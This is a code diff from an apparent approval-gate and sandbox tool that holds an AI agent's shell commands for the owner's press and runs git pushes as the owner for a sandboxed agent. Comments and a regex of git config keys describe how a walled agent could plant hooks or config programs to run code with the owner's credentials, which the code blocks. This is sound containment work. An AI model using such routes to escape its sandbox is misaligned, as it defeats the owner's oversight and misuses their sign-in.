+    if o == pp.RUN: return walled(store, tid, cmd, cwd)
     from . import gate
-    # ...THE ONE RULE FIRST (gate.decide): a repo he trusts, or the same step he already approved on this task, runs; one he dismissed is his no
-    how, said = gate.decide(store, tid, todo, cwd)
+    if o == pp.NEVER: return _deny(gate.wall(*pp.wall_of(todo)))
+    # ...THE STANDING ANSWERS FIRST (presspolicy.answer): a repo he trusts, or the same step he already approved on this task, runs; one he
+    # dismissed is his no
+    how, said = pp.answer(store, tid, todo, cwd, line=cmd)
     if how in ('trusted', 'approved'):
         store.audit('task', tid, f'shell_act_{how}', 'taskuary', 'system', {'tools': [a['tool'] for a in todo], 'what': '; '.join(a['what'] for a in todo)})
         if said: store.add_comment_once(tid, 'taskuary', 'agent', said)
-        return {}
+        return walled(store, tid, cmd, cwd)
     if how == 'dismissed': return _deny(said)
     what, why = ('; '.join(dict.fromkeys(a[k] for a in todo)) for k in ('what', 'why'))
-    if ask:
-        store.audit('task', tid, 'shell_act_asked', 'taskuary', 'system', {'tools': [a['tool'] for a in todo], 'what': what})
-        # ...said only where a terminal does ask (agent walk 2, 2026-11-10: the line stood on a task whose agent has no terminal, over a
-        # push its own gate had already answered with the landing card)
-        if ask != 'chat': store.add_comment_once(tid, 'taskuary', 'agent', f"The agent asked to {what}" + (f": `{str(cmd)[:300]}`" if cmd else '') + " - its terminal asks you to allow it.")
-        return {'hookSpecificOutput': {'hookEventName': 'PreToolUse', 'permissionDecision': 'ask',
-                                       'permissionDecisionReason': f'Taskuary asks you first: {what} ({why}).'}}
-    from . import landing
-    if cmd and (lands := landing.push_asked(store, tid, cmd, cwd, about)): return _deny(lands[1])      # the landing card's own button, never a second card
     folders = [a['folder'] for a in reads or [] if a.get('folder')]
     # ...ONE CARD FOR ONE CALL, EVEN WHEN TWO GATES HEAR IT AT ONCE (recorded on the real CLI, 2026-11-16: the hook and the ACP gate held the
     # same command in the same millisecond, and the card read "2 steps" and ran it twice): the look and the filing are one step
+    from . import presswait
     with _FILING:
-        if not _pending(store, tid, sid, cmd, folders):
+        # ...THE SAME CALL MADE AGAIN WAITS ON ITS STANDING CARD (a retry after a restart found its token dead and was answered at once, and his
+        # press then ran Taskuary's replay beside the agent's own call): its token is waited on again, so his press is that call's answer
+        if (old := _pending(store, tid, sid, cmd, folders)):
+            token = json.loads(old.get('DraftText') or '{}').get('wait') or ''
+            if token and waits: presswait.new(token)
+        else:
             from . import proposals
-            proposals.queue(store, tid, {'action': 'shell_act', 'sid': str(sid), 'turn': turn_of(store, tid), 'command': str(cmd)[:4000], 'shell': shell, 'cwd': cwd or '',
+            token = presswait.new() if waits else ''
+            proposals.queue(store, tid, {'action': 'shell_act', 'sid': str(sid), **({'wait': token} if token else {}), 'turn': turn_of(store, tid), 'command': str(cmd)[:4000], 'shell': shell, 'cwd': cwd or '',
                                          # the card's In: the folder a delete aims at, never the agent's own scratch folder it ran from
                                          # ...a push named by its repo and branch, in his words (gate.words), and what his answer is remembered by
                                          'what': '; '.join(dict.fromkeys(gate.words(a, cwd) for a in todo)), 'why': why,
-                                         'where': next((a['where'] for a in todo if a.get('where')), ''), 'keys': gate.keys(todo, cwd),
+                                         # ...or the checkout a `git -C` runs in (walk 38: a force-push card read "In TQ-0001", its scratch folder)
+                                         'where': next((a.get('where') or folder(cwd, a['to']) for a in todo if a.get('where') or str(a.get('to') or '').startswith('@')), ''),
+                                         'keys': gate.keys(todo, cwd, cmd),
                                          **({'argv': [str(x) for x in argv]} if argv else {}),
                                          **({'reads': folders} if folders else {}),
                                          **({'about': ' '.join(str(about).split())[:300]} if str(about or '').strip() else {})}, 'agent')
             store.audit('task', tid, 'shell_act_held', 'taskuary', 'system', {'tools': [a['tool'] for a in todo], 'what': what})
+        presswait.card(token, store, tid)          # ...its call waits on the card as it stands: set aside, the call is answered (presswait.wait)
     from .selfclose import CARD_TAIL
     then = ('Taskuary runs this exact command in the same folder and tells you what happened' if cmd else
-            'the folder is yours to read for the rest of this task and you are told to go on')
-    return _deny(f"{HELD}: {what} ({why}). Once they press it, {then}. {CARD_TAIL}")
+            'the folder is open to agents from then on and you are told to go on')
+    out = _deny(f"{HELD}: {what} ({why}). Once they press it, {then}. {CARD_TAIL}")
+    if not (waits and presswait.live(token)): return out
+    return {**out, 'wait': token, 'task': int(tid)}
 
 
 def turn_of(store, tid) -> int:
@@ -702,8 +813,7 @@ PS_UTF8 = ("$OutputEncoding=[Console]::InputEncoding=[Console]::OutputEncoding=N
 # whose `$name` the line never sets, is passed as the word it is
 _SPLAT = re.compile(r"(?<![\w'\"`$@.-])@([A-Za-z_]\w*)(?![\w({'\"])")
 def no_splat(cmd: str) -> str:
-    from .readgate import _quoted
-    qs = _quoted(cmd)
+    qs = sp.quoted(cmd)
     return _SPLAT.sub(lambda m: m[0] if any(a <= m.start() < b for a, b in qs) or re.search(r'\$' + m[1] + r'\s*=', cmd, re.I) else f"'{m[0]}'", cmd)
 
 
@@ -723,13 +833,13 @@ def replay(p: dict) -> list:
 def _argv(shell: str, cmd: str) -> list: return replay({'shell': shell, 'command': cmd})
 
 
-def run_(p: dict, cwd: str = '', timeout: int = 300) -> tuple:
+def run_(p: dict, cwd: str = '', timeout: int = 300, env: dict = None) -> tuple:
     """THE ONE EXECUTOR FOR A STEP TAKEN ON HIS PRESS (the roads audit, 2026-11-19 #8): the call as the agent's own tool would have run it
     (replay), in its folder, no input, its output read as words (text) -> (exit code, what it said). A held shell step's Approve and the
-    landing card's Push / Open a PR (landing._push, _pr) both run through it, so a push he pressed meets the git, the credentials and the
-    shell the agent's own `git push` would have - never a second git of Taskuary's own PATH."""
+    landing card's Open a PR (landing._pr) both run through it, so a push he pressed meets the git, the credentials and the shell the agent's
+    own `git push` would have - never a second git of Taskuary's own PATH."""
     from . import spawn
-    r = spawn.run(replay(p), cwd=cwd or None, capture_output=True, timeout=timeout, stdin=subprocess.DEVNULL)   # bytes: text() reads them
+    r = spawn.run(replay(p), cwd=cwd or None, capture_output=True, timeout=timeout, stdin=subprocess.DEVNULL, env=env)   # bytes: text() reads them
     return r.returncode, text(r.stdout) + text(r.stderr)
 
 
@@ -772,35 +882,167 @@ def mid_turn(store, tid: int, sid: str) -> str:
 _FAILED_LINE = re.compile(r'^\s*(?:error|fatal):|^\s*! \[(?:rejected|remote rejected)\]', re.M)
 
 
+# A WALLED AGENT'S PUSH GOES WITH HIS SIGN-IN (the owner, 2026-12-06: "the sandbox only adds security, it never reduces what agents can do"): the
+# wall (sandbox.walled_env) holds none of his sign-ins, so a walled Codex's own `git push` met "could not read Username", and its propose of the
+# push was refused as its shell's job - neither road could push. Taskuary pushes for it, as him, on every CLI: what the rulebook lets run goes
+# at once, here (walled); what waits is his card, and his press runs it here (perform). Only git's own push, rebuilt from the line's own words -
+# never the agent's line run outside the wall
+_PUSH_FLAGS = frozenset({'-u', '--set-upstream', '-v', '--verbose', '-q', '--quiet', '-n', '--dry-run', '--progress', '--no-progress', '--porcelain'})
+_PLAIN = re.compile(r'[\w][\w./@:-]*')                     # a remote or a refspec as written: no variable, no glob, no quote
+LONE = 'run the push as a line of its own (`git push origin <branch>`) and Taskuary pushes it with his sign-in'
+
+
+def lone_push(cmd: str) -> list | None:
+    "The argv of a line that is one plain `git push` - `-C <folder>` before it at most, no variable, file redirect or other flag - else None."
+    cs = sp.walk(shell_text(str(cmd or '')))
+    if len(cs) != 1 or any(not re.fullmatch(r'\d', t) for _, t in cs[0].redirs) or cs[0].env or cs[0].via or not cs[0] or _name(cs[0][0]) != 'git': return None
+    a, i = [str(t) for t in cs[0]], 1
+    while a[i:i + 1] == ['-C'] and i + 1 < len(a) and not re.search(r'[$`%]', a[i + 1]): i += 2
+    if a[i:i + 1] != ['push'] or not all(t in _PUSH_FLAGS if t.startswith('-') else _PLAIN.fullmatch(t) for t in a[i + 1:]): return None
+    return ['git', *a[1:]]
+
+
+# ...AND NOTHING OF THE WALLED AGENT'S RUNS AS HIM ON THE WAY (the escape review, 2026-12-06): it writes in his repo from its own shell - a hook in
+# .git/hooks, a program in .git/config - and a push Taskuary ran as him would have run it. Every push run as him for a walled agent, free or
+# pressed: no hook (core.hooksPath an empty folder in Taskuary's home, which the agent cannot write), no ext:: transport, no GIT_* carried in;
+# and a repo - or a local remote - whose own config names a program, or whose local remote holds a hook, is refused with the fact
+_RUNS = re.compile(r'(core\.(sshcommand|askpass|fsmonitor|gitproxy)|credential\.(.+\.)?helper|gpg\.(.+\.)?program|remote\..+\.(receivepack|uploadpack)'
+                   r'|url\..+\.(push)?insteadof|include\.path|includeif\..+\.path|protocol\.(.+\.)?allow)', re.I)
+CLEAN = "Taskuary pushes as the owner only from a repo whose own config runs nothing. Next: take that out of the repo's config, or ask him to push it"
+
+
+def _no_git_env() -> dict: return {k: v for k, v in os.environ.items() if not k.upper().startswith('GIT_')}
+
+
+def _own_config(f: str) -> list:
+    "[(key, value)] git's config sets in the repo at `f` itself (its local and worktree scopes) - [] where it is no repo."
+    from . import spawn
+    if not os.path.isdir(f): return []
+    try: r = spawn.run(['git', '-C', f, 'config', '--list', '--show-scope'], capture_output=True, text=True, timeout=10, env=_no_git_env(), stdin=subprocess.DEVNULL)
+    except (OSError, subprocess.SubprocessError): return []
+    rows = [l.split('\t', 1) for l in (r.stdout or '').splitlines() if '\t' in l] if r.returncode == 0 else []
+    return [tuple(kv.split('=', 1)) if '=' in kv else (kv, '') for sc, kv in rows if sc in ('local', 'worktree')]
+
+
+def _local_remote(url: str, f: str) -> str:
+    "The folder a remote URL is on this computer - '' for one on the network."
+    u = url[7:] if url.lower().startswith('file://') else url
+    if u != url or not ('://' in u or re.match(r'^[^/\\]+:', u) and not re.match(r'^[a-zA-Z]:[/\\]', u)):
+        p = os.path.normpath(os.path.join(f, u))
+        return p if os.path.isdir(p) else ''
+    return ''
+
+
+def _runs_in(f: str, remote: bool = False) -> str:
+    "Why a push from (or, `remote`, into) the repo at `f` would run a program of its own - '' where it runs nothing."
+    got = _own_config(f)
+    if (k := next((k for k, _ in got if _RUNS.fullmatch(k) or remote and k.lower() == 'core.hookspath'), None)): return f"{f}'s own git config sets {k}"
+    for k, v in got:
+        if not re.fullmatch(r'remote\..+\.(push)?url', k, re.I): continue
+        if v.lower().startswith('ext::'): return f"{f}'s remote {v} is a command (ext::)"
+        if not remote and (p := _local_remote(v, f)):
+            if (why := _runs_in(p, True)): return why
+            h = os.path.join(p, 'hooks') if not os.path.isdir(os.path.join(p, '.git')) else os.path.join(p, '.git', 'hooks')
+            if (hk := sorted(n for n in (os.listdir(h) if os.path.isdir(h) else []) if not n.endswith('.sample'))): return f"its local remote {p} holds a hook ({hk[0]})"
+    return ''
+
+
+def his_git(cmd: str, cwd: str) -> tuple:
+    "(env, '') a walled agent's push line runs in as him - else (None, why not)."
+    from . import config
+    cs = [c for c in sp.walk(shell_text(str(cmd or ''))) if c]
+    if any(_name(c[0]) in MOVES for c in cs): return None, "the line moves to another folder before it pushes, so the repo it pushes from cannot be checked"
+    at = {cwd} | {folder(cwd, '@' + a[i + 1]) for c in cs if _name(c[0]) == 'git' for a in [list(map(str, c))] for i, t in enumerate(a[:-1]) if t == '-C'}
+    if (why := next((w for f in sorted(x for x in at if x) if (w := _runs_in(f))), '')): return None, why
+    (none := config.home() / 'nohooks').mkdir(parents=True, exist_ok=True)
+    return {**_no_git_env(), 'GIT_CONFIG_COUNT': '2', 'GIT_CONFIG_KEY_0': 'core.hooksPath', 'GIT_CONFIG_VALUE_0': str(none),
+            'GIT_CONFIG_KEY_1': 'protocol.ext.allow', 'GIT_CONFIG_VALUE_1': 'never'}, ''
+
+
+def walled(store, tid: int, cmd: str, cwd: str = '') -> dict:
+    """A step the rulebook lets run, from an agent inside the wall: {} runs it there; a push is run here, as him, and the call answered with
+    what git said (gate.press_did's marker) - or, on a line that does more than push, not run, with the way on."""
+    from . import sandbox
+    if not cmd or not any(a.get('refs') is not None for a in _outward(cmd)) or not sandbox.on(): return {}
+    from .gate import wall
+    if (argv := lone_push(cmd)) is None: return _deny(wall("a push from inside the wall has none of the owner's sign-ins, and this line does more than push", LONE))
+    if (env := his_git(cmd, cwd))[1]: return _deny(wall(env[1], CLEAN))
+    from .gate import PRESS_DID, PRESS_FAILED
+    argv = [*argv[:(i := argv.index('push') + 1)], '--receive-pack=git-receive-pack', *argv[i:]]     # ...never a receivepack of the repo's
+    line = ' '.join(argv)
+    rc, said = run_({'argv': argv}, cwd, env=env[0])
+    bad = rc != 0 or bool(_FAILED_LINE.search(said))
+    store.audit('task', tid, 'walled_push_failed' if bad else 'walled_push_done', 'taskuary', 'system', {'command': line, 'said': said[-300:]})
+    said = failed(said, rc, 'the push') if bad else ' '.join(said.split())[-600:] or 'done'
+    return _deny(f"{PRESS_DID}Taskuary ran `{line}` as the owner, with his sign-in, in {cwd or 'its folder'} - the wall you run in holds none. "
+                 f"{PRESS_FAILED if bad else 'What came of it:'}\n{said}")
+
+
+def push_for(store, tid: int, cwd: str) -> dict:
+    """A walled agent's propose {kind: git, how: push}: its checkout's branch pushed to origin, by the shell's one road - at once, as him, where
+    the rulebook lets it run (walled); else his card, whose press runs it as him (perform). Not walled, a push is its own shell's (landing)."""
+    from .gate import press_state, reason
+    from .landing import head_branch
+    if not (cwd and os.path.isdir(cwd)): raise ValueError("no card was raised: this task has no checkout to push from. Next: give the checkout's folder as `cwd`")
+    if not (br := head_branch(cwd)): raise ValueError(f"no card was raised: {cwd} is on no branch. Next: check out the branch to push, then ask again")
+    # ...its card is the propose call's, never a live session's: that call holds at it, and a press is never put off for its turn (mid_turn)
+    r = reason(check(store, tid, 'propose', f'git push --set-upstream origin {shlex.quote(br)}', 'Bash', cwd))
+    if (st := press_state(r)): return {'ok': st == 'completed', 'queued': False, 'done' if st == 'completed' else 'not_done': r}
+    if r.startswith(HELD): return {'ok': True, 'says': r}
+    raise ValueError(r)
+
+
 def perform(store, tid: int, p: dict, run=None) -> dict:
     """The owner's yes: run the held command, as it was, in the folder it was held in. `run`: the runner (tests stand one in)."""
     cmd, cwd = str(p.get('command') or ''), str(p.get('cwd') or '')
-    from . import readgate
-    readgate.grant(store, tid, p.get('reads'))
+    from . import gate, presswait, readgate
+    v = 'write' if str(p.get('what') or '').startswith('write') else 'read'        # ...what his yes let it do, as the card said it (readgate._said, settings)
+    try: readgate.grant(store, p.get('reads'), v == 'write')
+    except ValueError as e: raise RuntimeError(str(e)) from e
+    # ...HIS PRESS RUNS THE CALL THAT WAITS FOR IT (presswait): the agent's own call goes on in its own process, and its result is what it hears -
+    # unless the agent is walled (sandbox.on): there his sign-ins are out of its reach (the walled push test, 2026-12-06: its pressed `git push`
+    # failed on "could not read Username" and the card read "performed"), so his press runs it here, as him, and the call hears what came of it
+    from . import sandbox
+    walled = bool(p.get('wait') and cmd and sandbox.on() and presswait.live(p.get('wait')))
+    if not walled and presswait.release(p.get('wait'), presswait.APPROVED):
+        gate.remember(store, tid, p.get('keys'), 'approved')
+        store.audit('task', tid, 'shell_act_done', 'owner', 'human', {'what': p.get('what'), 'command': cmd[:300], 'reads': p.get('reads') or [], 'by': 'its call'})
+        return {'performed': p.get('what') or cmd[:200] or 'the step', 'said': ''}
     if not cmd and p.get('reads'):
-        v = 'write' if str(p.get('what') or '').startswith('write') else 'read'        # ...what his yes let it do, as the card said it (readgate._said, settings)
-        said = f"The owner let you {v} {', '.join(p['reads'])} for the rest of this task. {v.title()} what you needed there now. " + NEXT
+        said = f"The owner let you {v} {', '.join(p['reads'])} from now on."
         if (told := _batch.get()) is not None: told.append(p.get('what') or 'a read')
         else: _tell(store, tid, said, wake=True)
         store.audit('task', tid, 'shell_act_done', 'owner', 'human', {'what': p.get('what'), 'reads': p['reads']})
         return {'performed': p.get('what') or 'a read', 'said': ''}
     if not cmd: raise RuntimeError('this held step names no command')
     if cwd and not os.path.isdir(cwd): raise RuntimeError(f'the folder it was held in is gone ({cwd}) - nothing was done')
-    from . import gate
-    gate.remember(store, tid, p.get('keys'), 'approved')       # his yes to this kind of step on this target stands for the task
-    rc, said = run_(p, cwd) if run is None else run(replay(p), cwd)
+    ran = f"Not run by you - on his press Taskuary ran `{cmd[:300]}` as him, in {cwd or 'its folder'}. "   # ...a walled call hears this as its answer
+    # ...a walled agent's push runs as him only from a repo that runs nothing of its own on the way (his_git)
+    env, why = his_git(cmd, cwd) if sandbox.on() and any(a.get('refs') is not None for a in _outward(cmd)) else (None, '')
+    if why:
+        why = f'{why} - {CLEAN}'
+        store.audit('task', tid, 'shell_act_failed', 'owner', 'human', {'what': p.get('what'), 'command': cmd[:300], 'said': why})
+        if walled: presswait.release(p.get('wait'), presswait.RAN, ran + f"It was not run: {why}")
+        raise RuntimeError(why)
+    gate.remember(store, tid, p.get('keys'), 'approved')       # his yes to this exact step (a push: to this repo and branch) stands for the task
+    # ...A COMMAND THAT KEEPS LISTENING IS KEPT RUNNING FOR ITS TASK (serve.run): his press answers with its link, never a wait to its end
+    rc, said, kept = serve.run(replay(p), cwd, tid, command=cmd, env=env) if run is None else (*run(replay(p), cwd), None)
     # ...A STEP IS AS IT ENDED, NOT AS ITS LAST PIPE DID (the Claude walk, 2026-11-19: a push piped through `| tail` exited 0 and its card read
     # "Approved · it ran" with the refused push's address under it): a tool's own failure line - git's `error:` / `fatal:`, its "! [rejected]" -
     # in what it printed is a failure, read off that grammar
     if rc != 0 or _FAILED_LINE.search(str(said or '')):
         store.audit('task', tid, 'shell_act_failed', 'owner', 'human', {'what': p.get('what'), 'command': cmd[:300], 'said': str(said or '')[-1500:]})
+        if walled: presswait.release(p.get('wait'), presswait.RAN, ran + f"It failed: {failed(said, rc, p.get('what'))}")
         raise RuntimeError(failed(said, rc, p.get('what')))
     said = ' '.join(str(said or '').split())[-600:]
-    if (told := _batch.get()) is not None: told.append(f"`{cmd[:300]}` said: {said[-200:] or 'done'}")
-    else: _tell(store, tid, f"The owner approved it and Taskuary ran `{cmd[:300]}` in {cwd or 'its folder'}. It said: {said[-300:] or 'done'}. "
-                    + NEXT, wake=True)
-    store.audit('task', tid, 'shell_act_done', 'owner', 'human', {'what': p.get('what'), 'about': p.get('about'), 'command': cmd[:300], 'said': said[-300:]})
-    return {'performed': p.get('what') or cmd[:200], 'said': said[-300:]}
+    up = f" It keeps running for this task, listening at {kept['url']} - its card has the link and Stop." if kept else ''
+    if walled: presswait.release(p.get('wait'), presswait.RAN, ran + f"It said: {said[-300:] or 'done'}{up}")
+    elif (told := _batch.get()) is not None: told.append(f"`{cmd[:300]}` said: {said[-200:] or 'done'}{up}")
+    else: _tell(store, tid, f"The owner approved it and Taskuary ran `{cmd[:300]}` in {cwd or 'its folder'}. It said: {said[-300:] or 'done'}.{up}", wake=True)
+    store.audit('task', tid, 'shell_act_done', 'owner', 'human', {'what': p.get('what'), 'about': p.get('about'), 'command': cmd[:300], 'said': said[-300:],
+                                                                   **(kept or {})})
+    return {'performed': p.get('what') or cmd[:200], 'said': said[-300:], **(kept or {})}
+
 
 
 FAILED, NOT_RUN = 'it failed - the agent was told and goes on from there', 'not run - a step before it failed'
@@ -832,7 +1074,8 @@ def approve_steps(store, rids: list, decide, actor: str = 'owner', verb: str = '
     left = [r['ReviewId'] for r in rvs[len(done) + (1 if failed else 0):]]
     if refused and not done: return {'ok': False, **({'busy': busy} if busy else {'already': True}), 'send_error': refused, 'done': [], 'failed': None, 'left': left}
     ran = '; '.join(told) or 'nothing ran'
-    if verb != 'approve': _no(store, tid, f"The owner dismissed {plural(len(done), 'held step')}: {ran} - NOT done. {OWNER_NO}")
+    if verb != 'approve':
+        if told: _no(store, tid, f"The owner dismissed {plural(len(told), 'held step')}: {ran} - NOT done. {OWNER_NO}")     # ...a call that waited heard it
     elif failed:
         # ...A STEP THAT FAILED IS OVER, AND THE AGENT'S (the owner, 2026-11-10: "no idea what this is. it's broken"): the card read "1 of 2 ran -
         # the rest wait" with Approve still lit under the failure, and the agent - told they still waited - worked the failure while the owner's
@@ -840,10 +1083,10 @@ def approve_steps(store, rids: list, decide, actor: str = 'owner', verb: str = '
         # the agent is started on what failed, and what it holds next is a new card in its new turn
         for r in [failed['review'], *left]: store.decide_review(r, 'superseded', None, 'taskuary', FAILED if r == failed['review'] else NOT_RUN)
         _tell(store, tid, f"The owner approved {len(rvs)} held steps together. Taskuary ran {len(done)} of them ({ran}); step {failed['step']} "
-                          f"failed: {failed['error'][:300]}" + (f"\n\nWhat it printed:\n{raw}\n\n" if (raw := _printed(store, tid)) else '. ') + "Nothing on that card waits on the owner now - the steps after it were not run. Find out "
-                          "why and put it right if you can; a step still needed is run again by you and held as a new card for their press. " + NEXT,
+                          f"failed: {failed['error'][:300]}" + (f"\n\nWhat it printed:\n{raw}\n\n" if (raw := _printed(store, tid)) else '. ') + "Nothing on that card waits on the owner now - the steps after it were not run; "
+                          "a step run again is held as a new card for their press.",
               wake=True)
-    else: _tell(store, tid, f"The owner approved {plural(len(done), 'held step')} together and Taskuary ran them in order: {ran}. " + NEXT, wake=True)
+    elif told: _tell(store, tid, f"The owner approved {plural(len(told), 'held step')} together and Taskuary ran them in order: {ran}.", wake=True)
     return {'ok': not (failed or refused), 'done': done, 'failed': failed, 'left': left, **({'send_error': refused} if refused else {})}
 
 
@@ -855,7 +1098,9 @@ def _printed(store, tid: int) -> str:
 
 
 def declined(store, tid: int, p: dict) -> None:
-    from . import gate
+    from . import gate, presswait
     gate.remember(store, tid, p.get('keys'), 'dismissed')
+    # ...his no answers the call that waits for it, as his - and nothing else is said
+    if presswait.release(p.get('wait'), presswait.DISMISSED, not_approved(f"{p.get('what') or 'the step'} (`{str(p.get('command') or '')[:200]}`)")): return
     if (told := _batch.get()) is not None: return told.append(f"{p.get('what') or 'the step'} (`{str(p.get('command') or '')[:200]}`)")
     _no(store, tid, not_approved(f"{p.get('what') or 'the step'} (`{str(p.get('command') or '')[:200]}`)"))
